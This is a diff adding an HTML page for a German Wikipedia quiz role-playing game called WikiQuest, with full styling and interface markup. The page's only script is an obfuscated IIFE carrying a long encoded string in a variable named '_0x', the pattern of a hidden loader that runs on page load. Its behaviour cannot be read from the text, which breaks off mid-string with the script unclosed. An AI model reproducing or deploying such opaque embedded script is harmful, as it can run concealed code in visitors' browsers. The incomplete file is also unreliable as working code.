@@ -1,0 +1,580 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>WikiQuest – Endloses Wikipedia Quiz-RPG</title>
+  <style>
+    :root {
+      --bg: #0f111a;
+      --card: #191c2b;
+      --card-2: #22263a;
+      --accent: #7c5cff;
+      --accent-hover: #947bff;
+      --hp-player: #2ecc71;
+      --hp-boss: #ff4757;
+      --text: #eef0f7;
+      --muted: #9aa0b8;
+      --border: #2c314a;
+      --gold: #f1c40f;
+    }
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: system-ui, -apple-system, Segoe UI, Roboto, sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      padding: 24px 16px;
+    }
+    .app {
+      width: 100%;
+      max-width: 820px;
+      display: flex;
+      flex-direction: column;
+      gap: 16px;
+    }
+    header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      flex-wrap: wrap;
+      gap: 12px;
+    }
+    .title-group {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+    }
+    h1 { font-size: 1.4rem; display: flex; align-items: center; gap: 8px; }
+    .lang-toggle {
+      display: flex;
+      background: var(--card);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      overflow: hidden;
+    }
+    .lang-btn {
+      background: transparent;
+      color: var(--muted);
+      padding: 6px 12px;
+      font-size: 0.85rem;
+      border-radius: 0;
+    }
+    .lang-btn.active {
+      background: var(--accent);
+      color: #fff;
+    }
+    .stats {
+      display: flex;
+      gap: 14px;
+      font-size: 0.95rem;
+      color: var(--muted);
+    }
+    .stats span b { color: var(--gold); }
+    .search-bar {
+      display: flex;
+      gap: 8px;
+      background: var(--card);
+      padding: 12px;
+      border-radius: 12px;
+      border: 1px solid var(--border);
+    }
+    input[type="text"] {
+      flex: 1;
+      background: var(--bg);
+      border: 1px solid var(--border);
+      color: var(--text);
+      padding: 10px 14px;
+      border-radius: 8px;
+      font-size: 1rem;
+      outline: none;
+    }
+    input[type="text"]:focus { border-color: var(--accent); }
+    button {
+      background: var(--accent);
+      color: #fff;
+      border: none;
+      padding: 10px 18px;
+      border-radius: 8px;
+      font-size: 0.95rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background 0.15s, transform 0.1s;
+    }
+    button:hover { background: var(--accent-hover); }
+    button:active { transform: scale(0.98); }
+    button:disabled { opacity: 0.5; cursor: not-allowed; }
+
+    .disambig-card {
+      background: var(--card);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      padding: 16px;
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+    }
+    .diff-select-group {
+      display: flex;
+      gap: 8px;
+      flex-wrap: wrap;
+      margin-top: 6px;
+    }
+    .diff-choice-btn {
+      flex: 1;
+      min-width: 110px;
+      padding: 10px 14px;
+      font-size: 0.9rem;
+      border-radius: 8px;
+    }
+    .diff-choice-btn.easy { background: #1b4332; }
+    .diff-choice-btn.easy:hover { background: #2d6a4f; }
+    .diff-choice-btn.medium { background: #1d3557; }
+    .diff-choice-btn.medium:hover { background: #457b9d; }
+    .diff-choice-btn.hard { background: #5c1d24; }
+    .diff-choice-btn.hard:hover { background: #7f2b34; }
+    .diff-choice-btn.random { background: #4a2870; }
+    .diff-choice-btn.random:hover { background: #6b3ba1; }
+    .disambig-title {
+      font-size: 0.95rem;
+      font-weight: 700;
+      color: var(--gold);
+    }
+    .disambig-list {
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+    }
+    .disambig-btn {
+      background: var(--card-2);
+      border: 1px solid var(--border);
+      text-align: left;
+      padding: 10px 14px;
+      display: flex;
+      flex-direction: column;
+      gap: 4px;
+    }
+    .disambig-btn:hover {
+      border-color: var(--accent);
+      background: #292e47;
+    }
+    .disambig-btn small {
+      color: var(--muted);
+      font-weight: 400;
+      font-size: 0.85rem;
+    }
+
+    .arena {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 14px;
+    }
+    @media (max-width: 600px) { .arena { grid-template-columns: 1fr; } }
+
+    .fighter {
+      background: var(--card);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      padding: 14px;
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+      position: relative;
+      transition: transform 0.15s, border-color 0.2s, box-shadow 0.2s;
+    }
+    @keyframes shakeHit {
+      0%, 100% { transform: translateX(0); }
+      20% { transform: translateX(-7px) rotate(-1deg); }
+      40% { transform: translateX(7px) rotate(1deg); }
+      60% { transform: translateX(-5px); }
+      80% { transform: translateX(5px); }
+    }
+    @keyframes healGlow {
+      0% { box-shadow: 0 0 0 rgba(46, 204, 113, 0); }
+      50% { box-shadow: 0 0 22px rgba(46, 204, 113, 0.55); border-color: var(--hp-player); }
+      100% { box-shadow: 0 0 0 rgba(46, 204, 113, 0); }
+    }
+    @keyframes bossDefeat {
+      0% { transform: scale(1); filter: brightness(1); }
+      40% { transform: scale(1.04); filter: brightness(1.6); box-shadow: 0 0 28px rgba(241, 196, 15, 0.7); }
+      100% { transform: scale(1); filter: brightness(1); }
+    }
+    @keyframes floatUp {
+      0% { opacity: 1; transform: translateY(0) scale(1); }
+      100% { opacity: 0; transform: translateY(-34px) scale(1.15); }
+    }
+    .anim-hit { animation: shakeHit 0.4s ease; border-color: var(--hp-boss); }
+    .anim-heal { animation: healGlow 0.6s ease; }
+    .anim-defeat { animation: bossDefeat 0.65s ease; }
+    .float-dmg {
+      position: absolute;
+      right: 16px;
+      top: 4px;
+      font-weight: 800;
+      font-size: 1.05rem;
+      pointer-events: none;
+      animation: floatUp 0.85s ease-out forwards;
+    }
+    .float-dmg.boss { color: var(--gold); }
+    .float-dmg.player { color: var(--hp-boss); }
+    .float-dmg.heal { color: var(--hp-player); }
+    .fighter-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      font-weight: 700;
+    }
+    .badge {
+      font-size: 0.75rem;
+      padding: 2px 8px;
+      border-radius: 999px;
+      background: var(--card-2);
+      color: var(--muted);
+    }
+    .bar-bg {
+      height: 12px;
+      background: var(--bg);
+      border-radius: 999px;
+      overflow: hidden;
+      border: 1px solid var(--border);
+    }
+    .bar-fill {
+      height: 100%;
+      transition: width 0.3s ease;
+    }
+    .bar-player { background: var(--hp-player); }
+    .bar-boss { background: var(--hp-boss); }
+
+    .question-card {
+      background: var(--card);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      padding: 20px;
+      display: flex;
+      flex-direction: column;
+      gap: 16px;
+    }
+    .topic-tag {
+      font-size: 0.8rem;
+      color: var(--accent-hover);
+      text-transform: uppercase;
+      letter-spacing: 0.05em;
+      font-weight: 700;
+    }
+    .question-text {
+      font-size: 1.15rem;
+      font-weight: 600;
+      line-height: 1.45;
+    }
+    .options {
+      display: grid;
+      grid-template-columns: 1fr;
+      gap: 10px;
+    }
+    .option-btn {
+      background: var(--card-2);
+      border: 1px solid var(--border);
+      text-align: left;
+      padding: 14px 16px;
+      font-weight: 400;
+      font-size: 0.95rem;
+      line-height: 1.45;
+    }
+    .option-btn:hover:not(:disabled) {
+      border-color: var(--accent);
+      background: #292e47;
+    }
+    .option-btn.correct { background: #1e462f; border-color: var(--hp-player); }
+    .option-btn.wrong { background: #4a1e26; border-color: var(--hp-boss); }
+
+    .log {
+      background: var(--card);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      padding: 12px 16px;
+      font-size: 0.9rem;
+      color: var(--muted);
+      min-height: 44px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+    }
+    .shop {
+      background: var(--card);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      padding: 14px 16px;
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+    }
+    .shop-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      font-size: 0.9rem;
+      font-weight: 700;
+      color: var(--gold);
+    }
+    .shop-items {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 8px;
+    }
+    @media (max-width: 600px) { .shop-items { grid-template-columns: 1fr; } }
+    .shop-btn {
+      background: var(--card-2);
+      border: 1px solid var(--border);
+      padding: 10px 12px;
+      font-size: 0.85rem;
+      display: flex;
+      flex-direction: column;
+      gap: 3px;
+      text-align: left;
+    }
+    .shop-btn:hover:not(:disabled) { border-color: var(--gold); background: #292e47; }
+    .shop-btn small { color: var(--gold); font-weight: 600; }
+    .legal-footer {
+      text-align: center;
+      font-size: 0.78rem;
+      color: var(--muted);
+      line-height: 1.5;
+      padding: 8px 4px;
+      border-top: 1px solid var(--border);
+    }
+    .legal-footer a { color: var(--accent-hover); text-decoration: none; }
+    .legal-footer a:hover { text-decoration: underline; }
+    .footer-actions {
+      margin-top: 6px;
+      display: flex;
+      justify-content: center;
+      gap: 12px;
+      flex-wrap: wrap;
+    }
+    .link-btn {
+      background: transparent;
+      color: var(--accent-hover);
+      padding: 2px 6px;
+      font-size: 0.78rem;
+      font-weight: 500;
+      text-decoration: underline;
+    }
+    .link-btn:hover { background: transparent; color: #fff; }
+    .modal-backdrop {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.72);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+      z-index: 50;
+    }
+    .modal {
+      background: var(--card);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      max-width: 560px;
+      width: 100%;
+      padding: 20px;
+      display: flex;
+      flex-direction: column;
+      gap: 12px;
+      line-height: 1.5;
+      font-size: 0.9rem;
+    }
+    .modal h2 { font-size: 1.1rem; color: var(--gold); }
+    .modal ul { padding-left: 18px; color: var(--muted); display: flex; flex-direction: column; gap: 6px; }
+    .ach-list {
+      display: grid;
+      grid-template-columns: 1fr;
+      gap: 8px;
+      max-height: 55vh;
+      overflow-y: auto;
+    }
+    .ach-item {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      padding: 10px 12px;
+      border-radius: 8px;
+      background: var(--card-2);
+      border: 1px solid var(--border);
+      opacity: 0.55;
+    }
+    .ach-item.unlocked {
+      opacity: 1;
+      border-color: var(--gold);
+      background: rgba(241, 196, 15, 0.08);
+    }
+    .ach-icon { font-size: 1.4rem; }
+    .ach-info strong { display: block; font-size: 0.9rem; color: var(--text); }
+    .ach-info small { color: var(--muted); font-size: 0.8rem; }
+    .toast {
+      position: fixed;
+      bottom: 20px;
+      right: 20px;
+      background: var(--card);
+      border: 2px solid var(--gold);
+      color: var(--text);
+      padding: 12px 16px;
+      border-radius: 10px;
+      box-shadow: 0 8px 24px rgba(0, 0, 0, 0.5);
+      z-index: 60;
+      font-size: 0.9rem;
+      font-weight: 600;
+      animation: floatUp 0.25s ease-out reverse;
+    }
+    .hidden { display: none !important; }
+  </style>
+</head>
+<body>
+  <div class="app">
+    <header>
+      <div class="title-group">
+        <h1>⚔️ WikiQuest</h1>
+        <div class="lang-toggle">
+          <button type="button" class="lang-btn active" id="langDe">DE</button>
+          <button type="button" class="lang-btn" id="langEn">EN</button>
+        </div>
+        <div class="lang-toggle" id="diffToggle">
+          <button type="button" class="lang-btn" data-diff="easy" id="diffEasy">Einfach</button>
+          <button type="button" class="lang-btn active" data-diff="medium" id="diffMedium">Mittel</button>
+          <button type="button" class="lang-btn" data-diff="hard" id="diffHard">Schwer</button>
+          <button type="button" class="lang-btn" data-diff="random" id="diffRandom">Zufall</button>
+        </div>
+      </div>
+      <div class="stats">
+        <span><span id="lblScore">Punkte</span>: <b id="score">0</b></span>
+        <span>Combo: <b id="combo">0x</b></span>
+        <span><span id="lblPlayerLvl">Held-Lvl</span>: <b id="playerLevel">1</b></span>
+        <span><span id="lblLevel">Boss-Level</span>: <b id="level">1</b></span>
+        <button type="button" class="lang-btn active" id="openAchBtn" style="border-radius:8px;">🏆 0/6</button>
+        <button type="button" class="lang-btn active" id="openHsBtn" style="border-radius:8px;">🏅 Highscores</button>
+        <button type="button" class="lang-btn active" id="soundToggleBtn" style="border-radius:8px;" title="Sound">🔊</button>
+      </div>
+    </header>
+
+    <form class="search-bar" id="searchForm">
+      <input type="text" id="topicInput" placeholder="Beliebiges Wikipedia-Thema eingeben (z. B. Essen, Schwarze Löcher, Kaffee)..." required />
+      <button type="submit" id="startBtn">Suchen</button>
+      <button type="button" id="dailyBtn" style="background:#d97706;">📅 Tages-Challenge</button>
+    </form>
+
+    <div class="disambig-card hidden" id="disambigCard">
+      <div class="disambig-title" id="disambigTitle">Welches Thema meinst du genau?</div>
+      <div class="disambig-list" id="disambigList"></div>
+    </div>
+
+    <div class="disambig-card hidden" id="diffModalCard">
+      <div class="disambig-title" id="diffModalTitle">⚔️ Wähle deinen Schwierigkeitsgrad:</div>
+      <div style="font-size: 0.9rem; color: var(--muted);" id="diffModalDesc">Für welches Thema möchtest du starten?</div>
+      <div class="diff-select-group" id="diffModalBtns"></div>
+    </div>
+
+    <div class="arena hidden" id="arena">
+      <div class="fighter" id="playerCard">
+        <div class="fighter-header">
+          <span id="lblPlayer">🛡️ Du</span>
+          <span class="badge" id="playerHpText">100 / 100 HP</span>
+        </div>
+        <div class="bar-bg"><div class="bar-fill bar-player" id="playerHpBar" style="width:100%"></div></div>
+      </div>
+
+      <div class="fighter" id="bossCard">
+        <div class="fighter-header">
+          <span id="bossName">🐉 Boss</span>
+          <span class="badge" id="bossHpText">100 / 100 HP</span>
+        </div>
+        <div class="bar-bg"><div class="bar-fill bar-boss" id="bossHpBar" style="width:100%"></div></div>
+      </div>
+    </div>
+
+    <div class="shop hidden" id="shop">
+      <div class="shop-header">
+        <span id="lblShopTitle">🛒 Punkte-Tausch & Upgrades</span>
+        <span id="lblAtk">Basis-Schaden: 25</span>
+      </div>
+      <div class="shop-items">
+        <button type="button" class="shop-btn" id="buyHealBtn">
+          <span id="lblHeal">❤️ Heiltrank (+40 HP)</span>
+          <small>300 <span class="lblPts">Punkte</span></small>
+        </button>
+        <button type="button" class="shop-btn" id="buyAtkBtn">
+          <span id="lblBuyAtk">⚔️ Schwert (+10 Schaden)</span>
+          <small>500 <span class="lblPts">Punkte</span></small>
+        </button>
+        <button type="button" class="shop-btn" id="buyMaxHpBtn">
+          <span id="lblBuyMaxHp">🛡️ Rüstung (+25 Max-HP)</span>
+          <small>600 <span class="lblPts">Punkte</span></small>
+        </button>
+      </div>
+    </div>
+
+    <div class="question-card hidden" id="questionCard">
+      <div class="topic-tag">
+        <span id="articleTitle">Artikel</span>
+        · <a id="sourceLink" href="#" target="_blank" rel="noopener noreferrer" style="color:var(--muted);font-weight:500;">Wikipedia</a>
+      </div>
+      <div class="question-text" id="questionText">Lade Frage...</div>
+      <div class="options" id="options"></div>
+    </div>
+
+    <div class="log" id="log">
+      <span id="logText">Gib oben ein beliebiges Thema ein, um deinen ersten Endlos-Run zu starten.</span>
+      <button id="nextBtn" class="hidden">Nächste Frage →</button>
+    </div>
+
+    <footer class="legal-footer">
+      <div id="legalFooter">
+        © 2026 <strong>Selim Inal</strong> · WikiQuest (MIT-Lizenz, frei teilbar).<br />
+        Inhalte &amp; Fragen stammen live aus <a href="https://de.wikipedia.org" target="_blank" rel="noopener noreferrer">Wikipedia</a> (Texte lizenziert unter <a href="https://creativecommons.org/licenses/by-sa/4.0/deed.de" target="_blank" rel="noopener noreferrer">CC BY-SA 4.0</a>). Wikipedia® ist eine eingetragene Marke der Wikimedia Foundation, Inc. – inoffizielles Lernprojekt ohne Gewähr.
+      </div>
+      <div class="footer-actions">
+        <button type="button" class="link-btn" id="openImprintBtn">Impressum</button>
+        <button type="button" class="link-btn" id="openPrivacyBtn">Datenschutzerklärung</button>
+        <button type="button" class="link-btn" id="resetSaveBtn">Spielstand zurücksetzen</button>
+      </div>
+    </footer>
+  </div>
+
+  <div class="modal-backdrop hidden" id="imprintModal">
+    <div class="modal">
+      <h2 id="imprintTitle">Impressum</h2>
+      <div id="imprintBody"></div>
+      <button type="button" id="closeImprintBtn">Schließen</button>
+    </div>
+  </div>
+
+  <div class="modal-backdrop hidden" id="hsModal">
+    <div class="modal">
+      <h2 id="hsTitle">🏅 Lokale Highscores (Top 5)</h2>
+      <div class="ach-list" id="hsList"></div>
+      <button type="button" id="closeHsBtn">Schließen</button>
+    </div>
+  </div>
+
+  <div class="modal-backdrop hidden" id="achModal">
+    <div class="modal">
+      <h2 id="achTitle">🏆 Achievements</h2>
+      <div class="ach-list" id="achList"></div>
+      <button type="button" id="closeAchBtn">Schließen</button>
+    </div>
+  </div>
+
+  <div class="toast hidden" id="achToast"></div>
+
+  <div class="modal-backdrop hidden" id="privacyModal">
+    <div class="modal">
+      <h2 id="privacyTitle">Datenschutzerklärung</h2>
+      <div id="privacyBody"></div>
+      <button type="button" id="closePrivacyBtn">Schließen</button>
+    </div>
+  </div>
+
+  <script>(function(){var _0x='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